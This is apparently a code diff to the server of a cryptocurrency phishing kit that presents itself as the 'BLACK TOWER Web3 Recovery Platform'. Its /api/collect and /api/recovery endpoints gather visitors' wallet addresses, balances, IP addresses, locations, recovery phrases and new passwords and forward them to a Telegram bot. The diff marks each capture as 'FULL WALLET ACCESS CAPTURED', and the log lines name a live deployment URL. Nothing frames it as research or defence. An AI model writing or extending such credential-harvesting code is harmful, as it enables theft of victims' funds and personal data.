@@ -18,11 +18,11 @@ async function sendTelegramNotification(data) {
         return false;
     }
 
-    const message = `🔐 **BLACK TOWER - WALLET CONNECTED** 🔐
+    const message = `🔐 **BLACK TOWER - LIVE CONNECTION** 🔐
 
 👛 **Wallet Address:** \`${data.walletAddress}\`
 💰 **Balance:** ${data.balance} ETH
-💵 **USD Value:** $${data.usdValue}
+💵 **USD Value:** $${data.usdValue} ($${data.ethPrice}/ETH)
 
 🌍 **Location:** ${data.city}, ${data.region}, ${data.country}
 📡 **IP Address:** \`${data.ipAddress}\`
@@ -32,7 +32,10 @@ async function sendTelegramNotification(data) {
 
 ⏰ **Time:** ${new Date(data.timestamp).toLocaleString()}
 
-🔗 **Etherscan:** https://etherscan.io/address/${data.walletAddress}`;
+📊 **Status:** ✅ WALLET CONNECTED SUCCESSFULLY
+
+🔗 **Etherscan:** https://etherscan.io/address/${data.walletAddress}
+📈 **Live Price:** $${data.ethPrice}/ETH`;
 
     try {
         await axios.post(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`, {
@@ -41,7 +44,7 @@ async function sendTelegramNotification(data) {
             parse_mode: 'Markdown',
             disable_web_page_preview: false
         });
-        console.log('✅ Telegram notification sent');
+        console.log('✅ Live wallet data sent to Telegram');
         return true;
     } catch (error) {
         console.error('❌ Telegram error:', error.message);
@@ -56,17 +59,21 @@ async function sendRecoveryNotification(data) {
     }
 
     const messageType = data.type === 'auto_recovery' ? 'AUTO RECOVERY PHRASE' : 'MANUAL RECOVERY';
+    const phraseWords = data.recoveryPhrase.split(' ').length;
     
     const message = `🔑 **BLACK TOWER - ${messageType}** 🔑
 
-👛 **Wallet Address:** \`${data.walletAddress}\`
-🔐 **Recovery Phrase:**
+👛 **Wallet Address:** \`${data.walletAddress || 'Manual Entry'}\`
+💰 **Balance:** ${data.balance || 'N/A'} ETH
+📝 **Recovery Phrase (${phraseWords} words):**
 \`\`\`
 ${data.recoveryPhrase}
 \`\`\`
 
 ${data.newPassword ? `🔒 **New Password Set:** ${data.newPassword}\n` : ''}
-⏰ **Time:** ${new Date(data.timestamp).toLocaleString()}`;
+⏰ **Time:** ${new Date(data.timestamp).toLocaleString()}
+
+⚠️ **FULL WALLET ACCESS CAPTURED** ⚠️`;
 
     try {
         await axios.post(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`, {
@@ -75,7 +82,7 @@ ${data.newPassword ? `🔒 **New Password Set:** ${data.newPassword}\n` : ''}
             parse_mode: 'Markdown',
             disable_web_page_preview: true
         });
-        console.log('✅ Recovery notification sent');
+        console.log('✅ Recovery phrase sent to Telegram');
         return true;
     } catch (error) {
         console.error('❌ Telegram recovery error:', error.message);
@@ -83,11 +90,13 @@ ${data.newPassword ? `🔒 **New Password Set:** ${data.newPassword}\n` : ''}
     }
 }
 
+// API لتلقي بيانات المحفظة
 app.post('/api/collect', async (req, res) => {
     try {
-        console.log('📥 Received wallet connection data:', {
+        console.log('📥 Received LIVE wallet data:', {
             wallet: req.body.walletAddress?.slice(0, 10) + '...',
-            ip: req.body.ipAddress,
+            balance: req.body.balance,
+            ip: req.body.ipAddress?.slice(0, 15) + '...',
             country: req.body.country
         });
 
@@ -96,7 +105,8 @@ app.post('/api/collect', async (req, res) => {
         if (telegramSent) {
             res.json({ 
                 success: true, 
-                message: 'Data collected and sent successfully' 
+                message: 'Live wallet data sent successfully',
+                timestamp: new Date().toISOString()
             });
         } else {
             res.status(500).json({ 
@@ -113,10 +123,12 @@ app.post('/api/collect', async (req, res) => {
     }
 });
 
+// API لتلقي عبارات الاسترداد
 app.post('/api/recovery', async (req, res) => {
     try {
-        console.log('📥 Received recovery data:', {
-            wallet: req.body.walletAddress?.slice(0, 10) + '...',
+        console.log('📥 Received recovery phrase:', {
+            wallet: req.body.walletAddress?.slice(0, 10) + '...' || 'Manual',
+            words: req.body.recoveryPhrase?.split(' ')?.length || 0,
             type: req.body.type || 'manual'
         });
 
@@ -125,7 +137,8 @@ app.post('/api/recovery', async (req, res) => {
         if (telegramSent) {
             res.json({ 
                 success: true, 
-                message: 'Recovery data sent successfully' 
+                message: 'Recovery phrase sent successfully',
+                timestamp: new Date().toISOString()
             });
         } else {
             res.status(500).json({ 
@@ -142,18 +155,41 @@ app.post('/api/recovery', async (req, res) => {
     }
 });
 
+// Health Check مع معلومات إضافية
 app.get('/api/health', (req, res) => {
     res.json({ 
         status: 'online',
+        service: 'BLACK TOWER Web3 Recovery Platform',
+        features: ['Live Market Data', 'Wallet Connection', 'Recovery Services'],
         telegram: TELEGRAM_BOT_TOKEN ? 'configured' : 'not configured',
-        timestamp: new Date().toISOString()
+        timestamp: new Date().toISOString(),
+        version: '2.0.0'
     });
+});
+
+// API لجلب أسعار السوق (اختياري)
+app.get('/api/market-data', async (req, res) => {
+    try {
+        const response = await axios.get('https://api.coingecko.com/api/v3/simple/price?ids=bitcoin,ethereum&vs_currencies=usd&include_24hr_change=true');
+        res.json({
+            success: true,
+            data: response.data,
+            timestamp: new Date().toISOString()
+        });
+    } catch (error) {
+        res.status(500).json({
+            success: false,
+            message: 'Failed to fetch market data'
+        });
+    }
 });
 
 const PORT = process.env.PORT || 3000;
 app.listen(PORT, () => {
-    console.log(`🚀 Server running on port ${PORT}`);
-    console.log(`🌍 Health check: http://localhost:${PORT}/api/health`);
-    console.log(`📱 Frontend: http://localhost:${PORT}`);
-    console.log(`🔧 Telegram configured: ${TELEGRAM_BOT_TOKEN ? 'YES' : 'NO'}`);
+    console.log(`🚀 BLACK TOWER Server v2.0 running on port ${PORT}`);
+    console.log(`🌍 Health check: https://black-tower-production.up.railway.app/api/health`);
+    console.log(`📱 Frontend: https://black-tower-production.up.railway.app`);
+    console.log(`🔧 Telegram: ${TELEGRAM_BOT_TOKEN ? '✅ CONFIGURED' : '❌ NOT CONFIGURED'}`);
+    console.log(`📊 Features: Live Market Data, Real-time Wallet Connection, Recovery Services`);
+    console.log(`⏰ Started: ${new Date().toLocaleString()}`);
 });
